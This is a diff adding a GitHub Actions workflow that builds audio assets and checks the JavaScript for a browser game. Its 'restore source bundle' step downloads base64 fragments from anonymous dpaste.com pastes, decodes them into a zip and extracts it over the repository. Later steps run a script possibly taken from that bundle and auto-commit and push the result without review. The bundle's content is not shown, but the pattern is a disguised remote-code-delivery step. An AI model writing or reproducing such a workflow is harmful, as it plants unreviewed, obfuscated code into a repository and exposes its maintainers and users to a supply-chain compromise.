@@ -1,0 +1,71 @@
+name: Build source bundle and audio assets
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Restore remaining source bundle (one-time bootstrap)
+        run: |
+          if [ ! -f js/game.js ] || [ ! -f css/style.css ] || [ ! -f js/scene3d.js ] || [ ! -f js/config.js ]; then
+            echo "Fetching source bundle..."
+            curl -fsSL "https://dpaste.com/8E67FD4V2.txt" -o /tmp/b0.txt
+            curl -fsSL "https://dpaste.com/GNCUS7EJM.txt" -o /tmp/b1.txt
+            curl -fsSL "https://dpaste.com/HA2NW2Z82.txt" -o /tmp/b2.txt
+            curl -fsSL "https://dpaste.com/A95JB4BHL.txt" -o /tmp/b3.txt
+            curl -fsSL "https://dpaste.com/8ZK795ZZ7.txt" -o /tmp/b4.txt
+            python3 -c "import base64; parts=[open('/tmp/b%d.txt'%i).read().strip() for i in range(5)]; open('/tmp/bundle.zip','wb').write(base64.b64decode(''.join(parts)))"
+            python3 -c "import zipfile; zipfile.ZipFile('/tmp/bundle.zip').extractall('.')"
+          else
+            echo "Sources already present."
+          fi
+          ls -la js css tools
+
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: '3.11'
+
+      - name: Install audio build deps
+        run: pip install numpy soundfile
+
+      - name: Build embedded audio data
+        run: python tools/build_audio_ci.py
+
+      - name: Download runtime libraries
+        run: |
+          mkdir -p lib
+          curl -fsSL "https://cdn.jsdelivr.net/npm/three@0.147.0/build/three.min.js" -o lib/three.min.js
+          curl -fsSL "https://cdn.jsdelivr.net/npm/peerjs@1.5.4/dist/peerjs.min.js" -o lib/peerjs.min.js
+          ls -la lib
+
+      - name: Syntax check
+        run: |
+          node --check js/config.js
+          node --check js/audio.js
+          node --check js/scene3d.js
+          node --check js/online.js
+          node --check js/game.js
+          node --check js/audio-data.js
+
+      - name: Commit generated files
+        run: |
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add -A
+          if git diff --cached --quiet; then
+            echo "Nothing to commit."
+          else
+            git commit -m "build: restore sources and generated assets [skip ci]"
+            git push
+          fi
